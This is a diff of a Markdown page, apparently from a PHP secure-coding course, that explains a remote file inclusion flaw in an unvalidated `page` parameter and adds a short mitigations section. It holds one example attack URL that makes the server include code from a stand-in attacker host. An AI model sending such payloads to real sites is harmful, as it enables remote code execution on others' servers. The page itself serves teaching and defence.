@@ -16,3 +16,11 @@ The parameter `page` gets passed via a `$_GET` method and id there is no validat
 ```
 http://www.example.com/index.php?page=http://attacker.com/attack.php
 ```
+
+![image](https://github.com/theoriginalvisagie/certified-secure-coder-php/assets/67701001/f5138554-9683-4520-8577-4af37f6d6e26)
+
+## Mitigations:
+
+We could use secure PHP frameworks and disable the `eval()` function. Furthermore by adding proper input validation and sanitization we secure our app even more. The last thing we could do is implement output validation.
+
+
